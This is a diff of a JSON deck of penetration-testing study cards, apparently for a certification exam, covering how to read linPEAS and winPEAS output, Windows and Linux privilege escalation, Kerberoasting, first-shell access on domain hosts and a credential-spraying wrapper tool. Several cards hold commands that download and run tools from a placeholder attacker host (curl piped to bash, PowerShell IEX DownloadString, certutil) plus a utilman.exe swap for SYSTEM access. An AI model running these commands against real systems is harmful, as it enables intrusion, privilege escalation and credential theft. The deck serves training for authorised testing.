@@ -13596,7 +13596,194 @@
     "cmd": "curl http://ATTACKER_IP/linpeas.sh | bash -s -- -a 2>&1 | tee linpeas.txt",
     "explanation": null
    }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-lpe-read",
+    "title": "Reading linPEAS — what each finding means and where to go",
+    "why": "the output, section by section, routed to its card"
+   }
   ]
+ },
+ {
+  "id": "v4-lpe-read",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "kind": "check",
+  "env": "linux",
+  "workflow": true,
+  "title": "Reading linPEAS — what each finding means and where to go",
+  "description": "The 95% and 99% banners are the leads, red/yellow is worth a look, the rest is inventory. Read the sections in this order; each line names the card that exploits it. Mind the false friends: SUID binaries that are normal on every Debian, kernel CVEs that ignore the patch.",
+  "objective": "Turn a linPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
+  "commands": [
+   {
+    "cmd": "grep -nE '95%|99%' /tmp/linpeas-output.txt | head -40",
+    "explanation": "The banners first. linPEAS marks the few findings it rates as near-certain privesc; one of these is usually the box"
+   },
+   {
+    "cmd": "grep -nE 'NOPASSWD|sudo -l|\\(ALL' /tmp/linpeas-output.txt; grep -nA25 'SUID' /tmp/linpeas-output.txt | grep -vE 'passwd|sudo$|su$|mount|umount|ping|chsh|chfn|newgrp|gpasswd|pkexec|fusermount|ssh-keysign|at$|dbus'",
+    "explanation": "sudo and SUID: a sudo rule or a non-standard SUID binary is a GTFOBins lookup away from root. The grep -v strips the binaries every Debian has"
+   },
+   {
+    "cmd": "grep -nEi 'cron|timer|writable|\\*' /tmp/linpeas-output.txt | grep -vE '^.*#' | head -40",
+    "explanation": "Cron, systemd timers and writable scripts or paths they call; a wildcard in a root cron is the tar trick. If cron looks empty, pspy shows what really runs"
+   },
+   {
+    "cmd": "grep -nEi 'password|passwd|secret|key|token|\\.conf|\\.env|\\.git|backup|\\.bak' /tmp/linpeas-output.txt | head -40",
+    "explanation": "Credentials: config files, .env and database settings in the web root, backups, history, keys. A password beats an exploit and usually reuses"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo -l",
+    "explanation": "Any entry -> GTFOBins sudo exploitation; (ALL) NOPASSWD or env_keep LD_PRELOAD -> Sudo permissions",
+    "env": "linux"
+   },
+   {
+    "cmd": "find / -perm -4000 -type f 2>/dev/null",
+    "explanation": "A SUID binary not in the standard set -> SUID exploitation by binary name (GTFOBins) or Shared library hijacking if it loads a missing .so",
+    "env": "linux"
+   },
+   {
+    "cmd": "getcap -r / 2>/dev/null",
+    "explanation": "cap_setuid, cap_dac_read_search, cap_sys_admin on an interpreter or tool -> Capabilities deep exploitation",
+    "env": "linux"
+   },
+   {
+    "cmd": "cat /etc/crontab; ls -la /etc/cron.d; timeout 2m ./pspy64",
+    "explanation": "A root cron calling a writable script -> Cron jobs; tar or rsync with * -> Wildcard injection; nothing visible but something runs -> pspy",
+    "env": "linux"
+   },
+   {
+    "cmd": "ls -la /etc/passwd /etc/shadow /etc/sudoers; find / -writable -type f 2>/dev/null | grep -vE 'proc|sys|dev' | head",
+    "explanation": "Writable /etc/passwd, a writable PATH directory used by root, a writable service file -> Writable files, PATH hijacking & /etc/passwd",
+    "env": "linux"
+   },
+   {
+    "cmd": "ss -tlnp | grep 127.0.0.1",
+    "explanation": "A localhost-only service the scan never saw -> Internal services & port forwarding. MySQL as root with FILE -> the UDF card",
+    "env": "linux"
+   },
+   {
+    "cmd": "id; cat /etc/group | grep -E 'docker|lxd|disk|adm'",
+    "explanation": "docker or lxd group -> Docker/LXD escape; disk or adm -> Disk group & adm group exploitation",
+    "env": "linux"
+   },
+   {
+    "cmd": "find /var/www /home /opt -maxdepth 3 -type f \\( -name '*.php' -o -name '*.env' -o -name '*.conf' -o -name '*.py' \\) 2>/dev/null | head -40",
+    "explanation": "db.php, .env, settings files two levels deep in the web root and home dirs -> Password hunting & credential reuse. The mentor sessions got root this way more than any other",
+    "env": "linux"
+   },
+   {
+    "cmd": "uname -a; cat /etc/os-release",
+    "explanation": "Old kernel on an old release -> Kernel exploits by version, last resort. False friend: linPEAS lists CVEs by version string, which ignores backported patches - verify before you compile",
+    "env": "linux"
+   }
+  ],
+  "expected": "Each grep prints matching lines with their section, or nothing. Nothing from the first three commands means the box escalates through a credential, a localhost service or a kernel - or not from here, and another host's credential is the way.",
+  "interpretation": "Read in the order of the primaries: the banners, then sudo and SUID, then cron and writable paths, then credentials. Stop at the first lead with a card and work it; everything below it is slower or weaker.\n\nFalse friends: the standard SUID set (passwd, sudo, mount, pkexec on a patched box); kernel CVEs matched on the version string alone; capabilities on binaries you cannot run; writable files under /proc and /dev; every green line. pkexec is only a lead when the box is older than the January 2022 patch.\n\nA credential line outranks every exploit line, and a localhost service often is the credential.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A sudo rule or SUID binary with a GTFOBins entry - record it in Evidence and go to the sudo card, or SUID exploitation by name.",
+    "next": "v3-lpe-1"
+   },
+   {
+    "set": "done_find",
+    "when": "A cron, timer or writable path lead - record it in Evidence and go to the cron card; wildcard and pspy cards are beside it.",
+    "next": "v3-sa-31"
+   },
+   {
+    "set": "done_find",
+    "when": "A credential - record it in Evidence and go to password hunting, then try it on every service and every other host.",
+    "next": "v3-sa-35"
+   },
+   {
+    "set": "done_none",
+    "when": "Every section read, no lead with a card - COMPLETE; the kernel card last, or escalate through another host's credential.",
+    "next": "v3-lpe-4"
+   },
+   {
+    "set": "review",
+    "when": "Leads you cannot place - check the false-friends list, then the situational-awareness card, before chasing them."
+   },
+   {
+    "set": "working",
+    "when": "Still reading. Stay on this until every red line has a card or a reason."
+   },
+   {
+    "set": "blocked",
+    "when": "The tool never finished or was killed by AV - fall back to the situational-awareness card and the manual checks. Note what is missing, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-28",
+    "title": "Run LinPEAS / linux-smart-enumeration",
+    "why": "producing the file this card reads"
+   },
+   {
+    "id": "v3-sa-30",
+    "title": "Sudo permissions",
+    "why": "sudo rules"
+   },
+   {
+    "id": "v3-lpe-1",
+    "title": "GTFOBins sudo exploitation",
+    "why": "the binary lookup"
+   },
+   {
+    "id": "v3-sa-29",
+    "title": "SUID / SGID binaries",
+    "why": "SUID leads"
+   },
+   {
+    "id": "v3-lpe-3",
+    "title": "Capabilities deep exploitation",
+    "why": "getcap hits"
+   },
+   {
+    "id": "v3-sa-31",
+    "title": "Cron jobs & scheduled tasks",
+    "why": "cron leads"
+   },
+   {
+    "id": "v3-sa-36a",
+    "title": "Wildcard injection (cron + tar/rsync)",
+    "why": "the * in a root cron"
+   },
+   {
+    "id": "v3-sa-36b",
+    "title": "pspy — monitor processes without root",
+    "why": "what really runs"
+   },
+   {
+    "id": "v3-sa-32",
+    "title": "Writable files, PATH hijacking & /etc/passwd",
+    "why": "writable leads"
+   },
+   {
+    "id": "v3-sa-35",
+    "title": "Password hunting & credential reuse",
+    "why": "credential lines"
+   },
+   {
+    "id": "v3-sa-36",
+    "title": "Internal services & port forwarding",
+    "why": "localhost listeners"
+   },
+   {
+    "id": "v3-sa-34",
+    "title": "NFS no_root_squash & Docker/LXD escape",
+    "why": "group leads"
+   },
+   {
+    "id": "v3-lpe-4",
+    "title": "Kernel exploits by version",
+    "why": "last resort"
+   }
+  ],
+  "tools": [],
+  "links": []
  },
  {
   "id": "v3-sa-29",
@@ -16067,10 +16254,6 @@
     "explanation": "Scripts left somewhere world-readable, and the ones scheduled tasks call. Hard-coded passwords live here"
    },
    {
-    "cmd": "Get-ChildItem -Path C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
-    "explanation": "Application local storage. Note-taking apps, mail clients and chat clients keep session files and SQLite databases with credentials in them"
-   },
-   {
     "cmd": "type C:\\Users\\Public\\Scripts\\*.* ; Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat",
     "explanation": "Scripts left in a world-readable place, and the ones scheduled tasks call. Hard-coded passwords live here"
    },
@@ -16123,16 +16306,16 @@
     "explanation": "Instant situational awareness in one line before you transfer anything: privileges, OS, listening ports, services and scheduled tasks"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\winpeas.exe",
-    "explanation": "Download WinPEAS to a writable path with certutil"
+    "cmd": "certutil -urlcache -f http://<KALI_IP>/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "explanation": "Download winPEAS to a writable path. On Kali it is at /usr/share/peass/winpeas/winPEASx64.exe - serve that directory with python3 -m http.server 80"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\winpeas.exe",
-    "explanation": "Run WinPEAS and read the highlighted (red/yellow) findings"
+    "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
+    "explanation": "Run it in the background to a file, the way the mentor sessions do, and keep enumerating by hand while it runs. Watching it scroll is the time sink"
    },
    {
-    "cmd": ".\\winPEASany.exe fast",
-    "explanation": "Fast mode: skips the slow filesystem searches. The right first pass when you are time-boxed"
+    "cmd": "type C:\\Windows\\Temp\\wp.txt | findstr /i /c:\"SeImpersonate\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable\" /c:\"password\" /c:\"cmdkey\"",
+    "explanation": "First read of the file: the eight words that have ended exam machines. Then the reading card for the rest of it"
    }
   ],
   "links": [
@@ -16211,6 +16394,14 @@
   ],
   "alternatives": [
    {
+    "cmd": "python3 peas2json.py wp.txt wp.json && python3 json2html.py wp.json wp.html",
+    "explanation": "Back on Kali: the PEASS-ng parsers turn the colour-coded dump into a clickable HTML report grouped by section - the mentors' ParsingPeas does the same. Not on this Kali; fetch parsers/ from the PEASS-ng repo"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
+    "explanation": "Fast mode skips the slow filesystem searches - the right first pass when you are time-boxed; rerun full later"
+   },
+   {
     "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PowerUp.ps1'); Invoke-AllChecks\"",
     "explanation": "PowerUp Invoke-AllChecks - in-memory, focused on service misconfigs and autologon creds",
     "note": "Fileless, so it often survives where the WinPEAS EXE is caught."
@@ -16232,7 +16423,179 @@
     "cmd": "copy \\\\tsclient\\evil\\PowerUp.ps1 C:\\Windows\\Temp\\PowerUp.ps1",
     "explanation": "[RDP] Copy PowerUp.ps1 from the drive share"
    }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-wpe-read",
+    "title": "Reading winPEAS — what each finding means and where to go",
+    "why": "the output, section by section, routed to its card"
+   }
   ]
+ },
+ {
+  "id": "v4-wpe-read",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "kind": "check",
+  "env": "windows",
+  "workflow": true,
+  "title": "Reading winPEAS — what each finding means and where to go",
+  "description": "Two thousand lines of colour at hour five. Red is a confirmed misconfiguration, yellow is worth a look, green is information. Read the sections in this order; each line here names the card that exploits it. Mind the false friends at the end.",
+  "objective": "Turn a winPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
+  "commands": [
+   {
+    "cmd": "findstr /i /c:\"SeImpersonate\" /c:\"SeAssignPrimary\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"SeDebug\" /c:\"SeLoadDriver\" C:\\Windows\\Temp\\wp.txt",
+    "explanation": "Token privileges first - the fastest wins on the exam. SeImpersonate or SeAssignPrimary: Potatoes. SeBackup/SeRestore: the hives card. SeDebug: LSASS. SeLoadDriver: the driver card"
+   },
+   {
+    "cmd": "findstr /i /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable Services\" /c:\"File Permissions\" /c:\"Folder Permissions\" C:\\Windows\\Temp\\wp.txt",
+    "explanation": "Misconfigurations: AlwaysInstallElevated (only real when BOTH hives say 1), an unquoted service path with a writable directory on it, a service whose binary or config you can modify"
+   },
+   {
+    "cmd": "findstr /i /c:\"password\" /c:\"cmdkey\" /c:\"DefaultPassword\" /c:\"autologon\" /c:\"PSReadline\" /c:\"Credentials\" C:\\Windows\\Temp\\wp.txt",
+    "explanation": "Credentials: autologon, Credential Manager, PowerShell history and transcripts, config files. A credential beats an exploit - it is quieter and it usually reuses"
+   },
+   {
+    "cmd": "findstr /i /c:\"127.0.0.1\" /c:\"0.0.0.0\" /c:\"Scheduled\" /c:\"Installed\" C:\\Windows\\Temp\\wp.txt",
+    "explanation": "Then position: localhost-only listeners (tunnel them), scheduled tasks with a writable target, and installed software with a version worth a searchsploit"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "whoami /priv",
+    "explanation": "SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege -> Token & privilege abuse (Potatoes) / Potato variants. Confirm the Spooler is running before PrintSpoofer: Get-Service Spooler",
+    "env": "windows"
+   },
+   {
+    "cmd": "whoami /priv | findstr /i \"SeBackup SeRestore\"",
+    "explanation": "SeBackupPrivilege -> SeBackupPrivilege exploitation (save the hives, secretsdump them). SeRestore is on the same card",
+    "env": "windows"
+   },
+   {
+    "cmd": "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated & reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+    "explanation": "AlwaysInstallElevated -> its card, only if both keys are 1. winPEAS flags it when one is set, which is the commonest false friend",
+    "env": "windows"
+   },
+   {
+    "cmd": "wmic service get name,pathname,startmode | findstr /i /v \"C:\\Windows\\\\\" | findstr /i /v \"\\\"\"",
+    "explanation": "Unquoted service path -> Unquoted service path exploitation. Only matters if a directory on the path is writable and the service restarts or runs as SYSTEM; winPEAS lists both conditions, read both",
+    "env": "windows"
+   },
+   {
+    "cmd": "icacls \"C:\\Program Files\\<APP>\\service.exe\"",
+    "explanation": "Modifiable service binary or its folder -> Service misconfigurations. (F) or (M) for your user or Users, not Administrators, is the one that counts",
+    "env": "windows"
+   },
+   {
+    "cmd": "schtasks /query /fo LIST /v | findstr /i /c:\"Task To Run\" /c:\"Run As User\"",
+    "explanation": "Scheduled task running as SYSTEM with a script or binary you can write -> Scheduled tasks & startup programs",
+    "env": "windows"
+   },
+   {
+    "cmd": "cmdkey /list & reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
+    "explanation": "Any credential line -> Password hunting on Windows, then the new-credential loop: try it on every service and every other host before escalating here",
+    "env": "windows"
+   },
+   {
+    "cmd": "netstat -ano | findstr LISTENING | findstr 127.0.0.1",
+    "explanation": "A service bound to localhost that the scan never saw -> Internal services & port forwarding. Databases and admin consoles live here",
+    "env": "windows"
+   },
+   {
+    "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"Hotfix\"",
+    "explanation": "Old build and few hotfixes -> Windows kernel exploits, last resort. The false friend: winPEAS lists CVEs by build without checking the patch, and a wrong kernel exploit costs a revert",
+    "env": "windows"
+   }
+  ],
+  "expected": "Each findstr prints the matching lines with the section header above them, or nothing. Nothing from the first three commands and this box escalates through position (a localhost service, a task) or a kernel - or not at all, and the credential route from another host is the way.",
+  "interpretation": "Read in the order of the primaries: privileges, then misconfigurations, then credentials, then position. Stop at the first red line with a card and work that card; winPEAS keeps running leads below it that are slower or weaker.\n\nFalse friends, in the order they waste time: AlwaysInstallElevated set in one hive only; folders writable by Administrators that winPEAS colours as writable; the long CVE list under the build number, which ignores installed patches; Credential Guard and LAPS lines on a standalone that mean nothing; every green line.\n\nA credential line outranks every exploit line: a password in a config file is quieter, surer, and usually opens another host too.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A privilege line - go to the Potatoes card, or the SeBackup card. Record it in Evidence first.",
+    "next": "v3-sa-39"
+   },
+   {
+    "set": "done_find",
+    "when": "A service, path or task you can modify - record it in Evidence and go to the service misconfiguration card.",
+    "next": "v3-sa-38"
+   },
+   {
+    "set": "done_find",
+    "when": "A credential line - record it in Evidence and go to password hunting to confirm it, then spray it.",
+    "next": "v3-sa-41"
+   },
+   {
+    "set": "done_none",
+    "when": "Every section read, nothing red with a card - COMPLETE; try the kernel card last, or escalate through another host's credential.",
+    "next": "v3-sa-42c"
+   },
+   {
+    "set": "review",
+    "when": "Red lines you cannot place - check the false-friends list above, then the situational-awareness card, before chasing them."
+   },
+   {
+    "set": "working",
+    "when": "Still reading. Stay on this until every red line has a card or a reason."
+   },
+   {
+    "set": "blocked",
+    "when": "The tool never finished or was killed by AV - fall back to the situational-awareness card and the manual checks. Note what is missing, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-37",
+    "title": "Run WinPEAS / PowerUp / Seatbelt",
+    "why": "producing the file this card reads"
+   },
+   {
+    "id": "v3-sa-39",
+    "title": "Token & privilege abuse (Potatoes)",
+    "why": "SeImpersonate"
+   },
+   {
+    "id": "v3-wpe-1",
+    "title": "SeBackupPrivilege exploitation",
+    "why": "SeBackup / SeRestore"
+   },
+   {
+    "id": "v3-sa-38",
+    "title": "Service misconfigurations",
+    "why": "modifiable services"
+   },
+   {
+    "id": "v3-wpe-10",
+    "title": "Unquoted service path exploitation",
+    "why": "unquoted paths"
+   },
+   {
+    "id": "v3-sa-42",
+    "title": "AlwaysInstallElevated & UAC bypass",
+    "why": "both hives set"
+   },
+   {
+    "id": "v3-sa-40",
+    "title": "Scheduled tasks & startup programs",
+    "why": "writable task targets"
+   },
+   {
+    "id": "v3-sa-41",
+    "title": "Password hunting on Windows",
+    "why": "credential lines"
+   },
+   {
+    "id": "v3-sa-42d",
+    "title": "Internal services & port forwarding (Windows)",
+    "why": "localhost listeners"
+   },
+   {
+    "id": "v3-sa-42c",
+    "title": "Windows kernel exploits",
+    "why": "last resort"
+   }
+  ],
+  "tools": [],
+  "links": []
  },
  {
   "id": "v3-sa-38",
@@ -17132,6 +17495,10 @@
    {
     "cmd": "diskshadow /s C:\\Windows\\Temp\\shadow.txt",
     "explanation": "diskshadow route: create a VSS copy to reach ntds.dit when a direct copy is locked"
+   },
+   {
+    "cmd": "whoami /priv | findstr /i SeRestore",
+    "explanation": "SeRestorePrivilege is the write-anywhere twin: with it enabled you can overwrite any file, so replacing C:\\Windows\\System32\\utilman.exe with cmd.exe and pressing Win+U on the lock screen gives SYSTEM. Needs a tool that enables the privilege (EnableAllTokenPrivs.ps1 or SeRestoreAbuse) and an RDP or console session"
    }
   ],
   "conditional": {
@@ -20643,6 +21010,10 @@
   ],
   "alternatives": [
    {
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "explanation": "The same roast with an NT hash instead of a password - a dumped hash you never cracked still asks the DC for every TGS (mentor session AD06)"
+   },
+   {
     "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
     "explanation": "The same crack with a rule set, which mutates each wordlist entry",
     "note": "Run this after the plain pass has exhausted, not instead of it, and leave it in another terminal rather than waiting on it."
@@ -21205,7 +21576,7 @@
   "env": "either",
   "workflow": true,
   "title": "First shell on this host — pick the door the credential opens",
-  "description": "A credential is not a shell. Four doors on a Windows host - SMB admin, WinRM, RDP, SSH on a Linux member - and the account's groups decide which one opens. Check all four from Kali in ten seconds, walk through the first that says Pwn3d!, read local.txt.",
+  "description": "On the AD set you arrive with a credential and nothing in the AD group says how to turn it into the first shell on the member server. The mentor sessions' rule fills that gap: use the credential through the least-privileged door its groups allow. Remote Management Users means WinRM, Remote Desktop Users means RDP, local Administrators means psexec, a Linux user means SSH, and if no door opens, the web app or a service on that host with default creds or a public exploit.",
   "objective": "Turn the credential you hold into a shell on this host by the least-privileged door its groups allow, and read local.txt before anything else.",
   "commands": [
    {
@@ -21231,6 +21602,10 @@
     "explanation": "SMB said Pwn3d!: a SYSTEM shell straight away, no privilege escalation needed on this host"
    },
    {
+    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "psexec caught by AV or the ADMIN$ write refused: the same SYSTEM-level execution over WMI with no service binary dropped"
+   },
+   {
     "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
     "explanation": "WinRM said Pwn3d!: a PowerShell shell as the user, with upload and download built in"
    },
@@ -21241,6 +21616,10 @@
    {
     "cmd": "ssh '<USER>'@$IP",
     "explanation": "SSH said [+]: a shell on the Linux member, or on a Windows host with OpenSSH, as the domain user"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares",
+    "explanation": "No door opened: see what the user can still read over SMB, then work this host like a standalone - the web app and every service on it, default credentials first, then a public exploit. The Web Attacks and Service Exploitation tabs are in this group"
    },
    {
     "cmd": "type C:\\Users\\'<USER>'\\Desktop\\local.txt & whoami & hostname & ipconfig",
@@ -21254,7 +21633,7 @@
    }
   ],
   "expected": "nxc prints [+] DOMAIN\\\\user:pass for a valid login and appends (Pwn3d!) on the protocol whose group the account is in; the matching shell step then lands a prompt on the host, and local.txt reads from the user's Desktop.",
-  "interpretation": "Use a credential through the least-privileged path its groups allow: WinRM needs Remote Management Users, RDP needs Remote Desktop Users, psexec needs local admin. Pwn3d! on SMB is admin - take psexec and skip privilege escalation on this host. Pwn3d! on WinRM or RDP only is a user shell - read local.txt, then the state card decides whether you escalate here or go at the domain. [+] with no Pwn3d! anywhere is a valid domain account with no door on this host: that is not a dead end, it is a spray - the same credential is tried on every other host in the set before you touch an exploit here.",
+  "interpretation": "Group to door: Remote Management Users -> WinRM (evil-winrm). Remote Desktop Users -> RDP (xfreerdp3). Local Administrators -> psexec, which is SYSTEM straight away; wmiexec when psexec is caught. A Linux user -> SSH. nxc tells you which without a shell: [+] is a valid login, (Pwn3d!) on smb is local admin, (Pwn3d!) on winrm or rdp is membership of that group.\n\nNo door at all is still an answer: the account is a domain user, so it reaches the domain (Kerberoast, BloodHound, the spray) even if it reaches nothing on this box, and the box itself is worked like a standalone - the web app and the services on it, default credentials before anything else, then a public exploit. Take the lowest door that opens, read local.txt, then go to the state card.\n\nUse a credential through the least-privileged path its groups allow: WinRM needs Remote Management Users, RDP needs Remote Desktop Users, psexec needs local admin. Pwn3d! on SMB is admin - take psexec and skip privilege escalation on this host. Pwn3d! on WinRM or RDP only is a user shell - read local.txt, then the state card decides whether you escalate here or go at the domain. [+] with no Pwn3d! anywhere is a valid domain account with no door on this host: that is not a dead end, it is a spray - the same credential is tried on every other host in the set before you touch an exploit here.",
   "decision": [
    {
     "set": "done_find",
@@ -21291,6 +21670,21 @@
     "id": "v3-ad-7",
     "title": "PsExec / WMI / WinRM",
     "why": "the same doors on the next host, with hashes too"
+   },
+   {
+    "id": "v3-sa-24",
+    "title": "Default credentials & brute force login",
+    "why": "no door: the web app on this host, defaults first"
+   },
+   {
+    "id": "v6-exp-smb",
+    "title": "SMB exploitation",
+    "why": "no door: the services on this host"
+   },
+   {
+    "id": "v4-ad-14-proof",
+    "title": "Capture this host's proof before moving on",
+    "why": "local.txt and proof.txt, the flag checklist"
    }
   ],
   "tools": [
@@ -27762,6 +28156,1165 @@
     "note": "Verify the current required format, filename convention and deadline in the official exam guide and your exam control panel."
    }
   ]
+ },
+ {
+  "id": "v4-tool-nxc-plus",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "nxc_plus — my multi-protocol nxc wrapper",
+  "description": "nmap service scan plus NetExec across every protocol in one run: null and guest sessions, shares, signing, OS; with a credential it dumps SAM/LSA, GPP, delegation, BloodHound and Kerberoast and tests reuse across every host. Enumeration only, never exploits. Repo: github.com/SoulReap3r/nxc_plus.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "usage: nxc_plus [-h] -t TARGET [-u USER] [-p PASS] [-H HASH] [-d DOMAIN] [-k]\n                [--protocols LIST] [--no-port-probe] [--max-cidr-hosts N]\n                [--timeout-skip] [--spray] [--spray-delay SECONDS] [-o FILE]\n                [--creds-file FILE] [--json-output FILE] [-S FILE]\n                [--script FILE] [--no-enum] [--no-deleg] [--no-nmap] [--full]\n                [--nmap-top N] [--nmap-rate N] [--nmap-timeout SEC] [-w N]\n                [--target-workers N] [-q] [-v] [--no-color] [--debug]\n\nnxc3 — all-in-one recon: nmap service scan + NetExec (nxc) across every protocol\nPoint it at a target (with or without creds). Discovers hosts, scans ports/services, tests creds where given, and surfaces next-step commands. Enumeration only — never exploits. (fork of Marksploit)\n\noptions:\n  -h, --help            show this help message and exit\n\nTARGET:\n  -t, --target TARGET   IP, hostname, CIDR, range (1.2.3.4-6), comma-\n                        separated, or file.\n\nCREDENTIALS (optional — omit for pure recon):\n  -u, --user USER       Username or file of usernames. Omit for\n                        unauthenticated recon only.\n  -p, --password PASS   Password or file of passwords.\n  -H, --hash HASH       NTLM hash (LM:NT or NT-only). File of hashes also\n                        accepted.\n  -d, --domain DOMAIN   Domain to authenticate against (passed to nxc as -d).\n                        Omit to let nxc auto-detect from the target.\n  -k, --kerberos        Use Kerberos ticket cache ($KRB5CCNAME). Cannot mix\n                        with -p/-H.\n\nPROTOCOLS:\n  --protocols LIST      Comma-separated subset to test. Default: all. Valid:\n                        smb,ssh,ldap,ftp,wmi,winrm,rdp,vnc,mssql,nfs\n  --no-port-probe       Skip TCP port probe — test all selected protocols\n                        regardless.\n  --max-cidr-hosts N    Max hosts to expand from a CIDR. Default: 1024.\n  --timeout-skip        If a host times out on one protocol, skip remaining\n                        protocols for that host immediately rather than\n                        waiting them out.\n\nSPRAY MODE  (lockout-safe AD spraying):\n  --spray               Enable spray mode: iterate credentials-first across\n                        all targets. One attempt per account per round — safe\n                        against lockout policies.\n  --spray-delay SECONDS\n                        Seconds to wait between spray rounds. Default: 0. Set\n                        0 for no delay (only safe on non-AD or permissive\n                        policy).\n\nOUTPUT:\n  -o, --output FILE     Path for the nxc raw log. Default: YYYY-MM-DD_HH-MM-\n                        SS.txt\n  --creds-file FILE     Append confirmed valid credentials to a TSV file.\n  --json-output FILE    Write full structured results to a JSON file.\n  -S, --save FILE       Save all formatted output to a plain-text file (ANSI\n                        stripped).\n  --script FILE         Write a ready-to-run bash script of all suggested\n                        commands. Script is chmod +x'd automatically.\n\nMISC:\n  --no-enum             Skip the automatic credentialed enumeration that runs\n                        on a valid login (shares + logged-on users, SAM/LSA\n                        dumps on an admin hit, GPP/autologin cred hunt on a\n                        DC). On by default.\n  --no-deleg            Skip the automatic read-only AD enrichment (delegation\n                        / roastability / MachineAccountQuota LDAP checks) that\n                        runs on a valid DC login.\n  -w, --workers N       Parallel workers per target. Default: 15.\n  --target-workers N    Parallel targets in normal mode. Default: 3.\n  -q, --quiet           Suppress banner and next-steps section.\n  -v, --verbose         Show [-] failure lines for every attempt.",
+  "commands": [
+   {
+    "cmd": "nxc_plus -t $IP",
+    "explanation": "Unauthenticated sweep: every listening protocol, null and guest, shares, signing, OS"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "The same sweep with a credential - what it reaches, and the credentialed enumeration behind it"
+   },
+   {
+    "cmd": "nxc_plus -t $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray --creds-file creds.tsv",
+    "explanation": "Lockout-safe spray across the set: one attempt per account per round; valid pairs appended to a TSV"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u '<USER>' -H '<NTHASH>' --script go.sh",
+    "explanation": "Pass the hash, and write every suggested follow-up into a runnable script"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc_plus -t $IP --protocols smb,winrm,rdp",
+    "explanation": "A subset when the box is slow or you only want the doors"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u '<USER>' -p '<PASS>' --no-nmap",
+    "explanation": "Skip the nmap stage when you already have the scan"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --full",
+    "explanation": "Everything, including the slow modules"
+   },
+   {
+    "cmd": "nxc_plus -t targets.txt -u users.txt -p passwords.txt --spray --spray-delay 30",
+    "explanation": "Lists on both sides with a delay between rounds for a strict lockout policy"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u '<USER>' -p '<PASS>' -S run.txt --json-output run.json",
+    "explanation": "Keep the formatted output and the structured results for the report"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -k",
+    "explanation": "Kerberos ticket from $KRB5CCNAME instead of a password"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-enum-nxcplus",
+    "title": "nxc_plus — run FIRST",
+    "why": "where it sits in the workflow"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "install": "Not a Kali package: on this box via ~/.local/bin/nxc_plus from the repo.",
+  "mine": true
+ },
+ {
+  "id": "v4-tool-nxc4",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "nxc4 — nmap recon, nxc intel, suggested next commands",
+  "description": "Three stages in one: nmap builds the service map, nxc runs against the services found on the ports they really listen on, then it prints the follow-up commands those findings justify. Enumeration only.",
